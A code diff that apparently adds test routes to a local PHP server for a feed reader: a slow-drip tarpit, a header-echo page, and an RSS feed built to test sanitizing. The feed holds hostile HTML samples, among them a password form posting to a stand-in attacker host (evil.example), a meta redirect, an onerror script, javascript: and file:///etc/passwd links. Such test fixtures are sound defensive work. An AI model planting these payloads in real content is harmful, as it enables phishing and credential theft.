@@ -253,6 +253,49 @@ switch ($path) {
         echo '</channel></rss>';
         return true;
 
+    case '/drip':
+        // Slow-drip tarpit: emits 1 byte every 0.35s so low-speed transfer guards must abort it quickly.
+        header('Content-Type: text/html; charset=utf-8');
+        for ($i = 0; $i < 30; $i++) {
+            echo 'a';
+            flush();
+            usleep(350000);
+        }
+        return true;
+
+    case '/echo-headers.html':
+        header('Content-Type: text/html; charset=utf-8');
+        $ua = $_SERVER['HTTP_USER_AGENT'] ?? '';
+        $ref = $_SERVER['HTTP_REFERER'] ?? '';
+        $inj = $_SERVER['HTTP_X_INJECTED'] ?? '';
+        echo '<html><body><p>UA=' . htmlspecialchars($ua, ENT_QUOTES, 'UTF-8')
+            . ' REF=' . htmlspecialchars($ref, ENT_QUOTES, 'UTF-8')
+            . ' XINJ=' . htmlspecialchars($inj, ENT_QUOTES, 'UTF-8')
+            . '</p></body></html>';
+        return true;
+
+    case '/fallback-nasty-feed.xml':
+        $port = $_SERVER['SERVER_PORT'] ?? 8082;
+        $base = "http://127.0.0.1:$port";
+        header('Content-Type: application/rss+xml; charset=utf-8');
+        $desc = '<p>Safe fallback text</p>'
+            . '<style>body{display:none}</style>'
+            . '<link rel="stylesheet" href="https://evil.example/x.css">'
+            . '<form action="https://evil.example/steal"><input type="password" name="pw"><button>Go</button></form>'
+            . '<meta http-equiv="refresh" content="0;url=https://evil.example">'
+            . '<template><img src="https://evil.example/t.png" onerror="alert(1)"></template>'
+            . '<a href="file:///etc/passwd">badfile</a>'
+            . '<img src="file:///etc/passwd" alt="badimg">'
+            . '<a href="mailto:hi@example.com">mail</a>'
+            . '<img src="https://ok.example/a.jpg" srcset="javascript:alert(9) 1x, file:///etc/passwd 2x, https://ok.example/a-2x.jpg 2x" alt="ok">';
+        echo '<?xml version="1.0" encoding="UTF-8"?>'
+            . '<rss version="2.0"><channel>'
+            . '<title>Fallback Nasty</title><link>' . $base . '/</link><description>d</description>'
+            . '<item><title>Fallback Item</title><link>' . $base . '/gone.html</link><guid>fn1</guid>'
+            . '<description>' . htmlspecialchars($desc, ENT_XML1 | ENT_QUOTES, 'UTF-8') . '</description>'
+            . '</item></channel></rss>';
+        return true;
+
     default:
         http_response_code(404);
         echo 'not found';
